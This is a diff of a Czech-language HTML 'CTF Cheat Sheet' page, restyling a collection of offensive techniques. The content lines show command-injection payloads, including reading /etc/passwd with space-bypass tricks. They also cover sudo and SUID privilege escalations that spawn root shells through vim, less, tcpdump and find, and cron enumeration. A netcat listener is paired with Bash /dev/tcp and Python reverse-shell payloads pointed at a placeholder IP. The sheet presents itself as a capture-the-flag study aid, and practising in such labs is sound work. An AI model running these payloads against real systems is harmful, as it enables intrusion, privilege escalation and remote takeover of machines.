@@ -5,154 +5,126 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>CTF Cheat Sheet</title>
     <style>
-        /* Tmavý minimalistický režim */
         :root {
-            --bg-color: #0d1117;
-            --container-bg: #161b22;
-            --text-color: #c9d1d9;
-            --accent-color: #58a6ff;
-            --heading-color: #d2a8ff;
-            --border-color: #30363d;
-            --code-bg: #010409;
-            --code-text: #79c0ff;
-            --highlight: #ff7b72;
+            --bg: #000000;
+            --text: #cccccc;
+            --muted: #666666;
+            --white: #ffffff;
+            --border: #333333;
+            --code-bg: #0a0a0a;
         }
 
         body {
-            background-color: var(--bg-color);
-            color: var(--text-color);
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Helvetica, Arial, sans-serif;
-            line-height: 1.6;
+            background-color: var(--bg);
+            color: var(--text);
+            font-family: monospace;
+            line-height: 1.5;
             margin: 0;
-            padding: 20px;
+            padding: 40px 20px;
         }
 
         .container {
-            max-width: 850px;
+            max-width: 800px;
             margin: 0 auto;
         }
 
         h1 {
-            text-align: center;
-            color: var(--accent-color);
-            border-bottom: 2px solid var(--border-color);
-            padding-bottom: 15px;
+            font-size: 1.5em;
+            font-weight: normal;
+            color: var(--white);
+            border-bottom: 1px solid var(--border);
+            padding-bottom: 10px;
             margin-bottom: 30px;
         }
 
-        /* Styl pro rozbalovací seznam (Accordion) */
+        /* Rozbalovací seznam */
         details {
-            background-color: var(--container-bg);
-            border: 1px solid var(--border-color);
-            border-radius: 8px;
-            margin-bottom: 15px;
-            overflow: hidden;
-            transition: all 0.3s ease;
-        }
-
-        details[open] {
-            border-color: var(--accent-color);
-            box-shadow: 0 0 10px rgba(88, 166, 255, 0.1);
+            margin-bottom: 10px;
+            border-bottom: 1px solid var(--border);
+            padding-bottom: 10px;
         }
 
         summary {
             cursor: pointer;
-            padding: 15px 20px;
-            font-size: 1.2em;
-            font-weight: bold;
-            color: var(--heading-color);
-            list-style: none; /* Skryje výchozí šipku */
+            color: var(--white);
+            list-style: none;
             display: flex;
             align-items: center;
+            outline: none;
         }
 
         summary::-webkit-details-marker {
-            display: none; /* Skryje šipku v Chrome/Safari */
+            display: none;
         }
 
         summary::before {
-            content: '▶';
-            font-size: 0.8em;
+            content: '[+]';
+            color: var(--muted);
             margin-right: 15px;
-            color: var(--accent-color);
-            transition: transform 0.3s ease;
+            font-size: 0.9em;
         }
 
         details[open] summary::before {
-            transform: rotate(90deg);
-        }
-
-        summary:hover {
-            background-color: rgba(88, 166, 255, 0.05);
+            content: '[-]';
         }
 
         .content {
-            padding: 0 20px 20px 20px;
-            border-top: 1px solid var(--border-color);
+            padding-top: 15px;
+            padding-left: 35px;
         }
 
         h3 {
-            color: var(--accent-color);
+            font-size: 1em;
+            color: var(--white);
+            font-weight: normal;
             margin-top: 20px;
             margin-bottom: 10px;
-            font-size: 1.1em;
+            text-decoration: underline;
+            text-decoration-color: var(--border);
         }
 
-        p {
-            margin-bottom: 15px;
+        p, ul, li {
+            margin-bottom: 10px;
         }
 
-        /* Styl pro kód */
+        ul {
+            padding-left: 20px;
+        }
+
         code {
-            background-color: rgba(110, 118, 129, 0.4);
-            color: var(--highlight);
-            padding: 0.2em 0.4em;
-            border-radius: 6px;
-            font-family: ui-monospace, SFMono-Regular, "SF Mono", Menlo, Consolas, "Liberation Mono", monospace;
-            font-size: 85%;
+            font-family: monospace;
+            color: var(--white);
+            background: none;
         }
 
         pre {
             background-color: var(--code-bg);
-            padding: 15px;
-            border-radius: 6px;
+            padding: 10px 15px;
+            border-left: 2px solid var(--muted);
             overflow-x: auto;
-            border: 1px solid var(--border-color);
-            margin-top: 10px;
-            margin-bottom: 15px;
+            margin: 10px 0;
         }
 
         pre code {
-            background-color: transparent;
-            color: var(--code-text);
-            padding: 0;
-            font-size: 90%;
-        }
-
-        ul {
-            padding-left: 25px;
-            margin-top: 10px;
-        }
-
-        li {
-            margin-bottom: 10px;
+            color: var(--text);
         }
 
         strong {
-            color: #ffa657;
+            color: var(--white);
+            font-weight: normal;
         }
     </style>
 </head>
 <body>
 
     <div class="container">
-        <h1>🛡️ Můj CTF Cheat Sheet</h1>
+        <h1>CTF Cheat Sheet</h1>
 
-        <!-- 1. Command Injection -->
         <details>
-            <summary>📡 1. Command Injection</summary>
+            <summary>1. Command Injection</summary>
             <div class="content">
                 <p><strong>Základní test:</strong> Do formuláře/URL zadej <code>127.0.0.1; id</code> nebo <code>127.0.0.1 | whoami</code>.</p>
+                
                 <h3>Oddělovače</h3>
                 <ul>
                     <li><code>;</code> (středník)</li>
@@ -160,20 +132,21 @@
                     <li><code>&&</code> (pokud první uspěje)</li>
                     <li><code>||</code> (pokud první selže)</li>
                 </ul>
+                
                 <h3>Obejití mezer</h3>
                 <pre><code>127.0.0.1;cat${IFS}/etc/passwd</code></pre>
+                
                 <h3>Slepá injekce (Blind)</h3>
                 <pre><code>127.0.0.1; sleep 10</code></pre>
             </div>
         </details>
 
-        <!-- 2. Privilege Escalation - Sudo -->
         <details>
-            <summary>👑 2. Privilege Escalation - Sudo</summary>
+            <summary>2. Privilege Escalation - Sudo</summary>
             <div class="content">
                 <p><strong>Průzkum:</strong> <code>sudo -l</code> (hledej NOPASSWD).</p>
                 
-                <h3>Rychlé exploity (GTFOBins -> Sudo)</h3>
+                <h3>Rychlé exploity</h3>
                 <ul>
                     <li><strong>Vim:</strong> <code>sudo vim -c ':!/bin/sh'</code></li>
                     <li><strong>Less/More/Man:</strong> <code>sudo less /etc/passwd</code> -> uvnitř napiš <code>!sh</code></li>
@@ -189,20 +162,18 @@ sudo tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /tmp/exploit -Z root
             </div>
         </details>
 
-        <!-- 3. Privilege Escalation - SUID -->
         <details>
-            <summary>🔑 3. Privilege Escalation - SUID</summary>
+            <summary>3. Privilege Escalation - SUID</summary>
             <div class="content">
                 <h3>Hledání SUID souborů</h3>
                 <pre><code>find / -perm -4000 -type f 2>/dev/null</code></pre>
                 <p><strong>Zneužití:</strong> Pokud najdeš program (např. <code>find</code>, <code>nmap</code>), jdi na GTFOBins -> SUID.</p>
-                <p><em>Příklad pro find:</em> <code>./find . -exec /bin/sh -p \; -quit</code> (Všimni si <code>-p</code>).</p>
+                <p>Příklad pro find: <code>./find . -exec /bin/sh -p \; -quit</code> (Všimni si <code>-p</code>).</p>
             </div>
         </details>
 
-        <!-- 4. Privilege Escalation - Cron -->
         <details>
-            <summary>⏱️ 4. Privilege Escalation - Cron</summary>
+            <summary>4. Privilege Escalation - Cron</summary>
             <div class="content">
                 <h3>Hledání zranitelností</h3>
                 <pre><code>cat /etc/crontab
@@ -213,18 +184,17 @@ ls -la /etc/cron.*</code></pre>
             </div>
         </details>
 
-        <!-- 5. Reverse Shell -->
         <details>
-            <summary>🐚 5. Reverse Shell</summary>
+            <summary>5. Reverse Shell</summary>
             <div class="content">
-                <h3>Krok 1: Posluchač (na tvém stroji)</h3>
+                <h3>Krok 1: Posluchač</h3>
                 <pre><code>nc -lvnp 4444</code></pre>
 
-                <h3>Krok 2: Payload (přes Command Injection)</h3>
-                <p><strong>Bash:</strong></p>
+                <h3>Krok 2: Payload</h3>
+                <p>Bash:</p>
                 <pre><code>; bash -i >& /dev/tcp/TVOJE_IP/4444 0>&1</code></pre>
                 
-                <p><strong>Python 3:</strong></p>
+                <p>Python 3:</p>
                 <pre><code>; python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("TVOJE_IP",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'</code></pre>
 
                 <h3>Krok 3: Upgrade Shellu</h3>
@@ -232,11 +202,10 @@ ls -la /etc/cron.*</code></pre>
             </div>
         </details>
 
-        <!-- 6. Tipy a triky -->
         <details>
-            <summary>💡 6. Tipy a triky</summary>
+            <summary>6. Tipy a triky</summary>
             <div class="content">
-                <h3>URL Encoding (pro prohlížeč)</h3>
+                <h3>URL Encoding</h3>
                 <ul>
                     <li>Středník <code>;</code> = <code>%3B</code></li>
                     <li>Ampersand <code>&</code> = <code>%26</code></li>
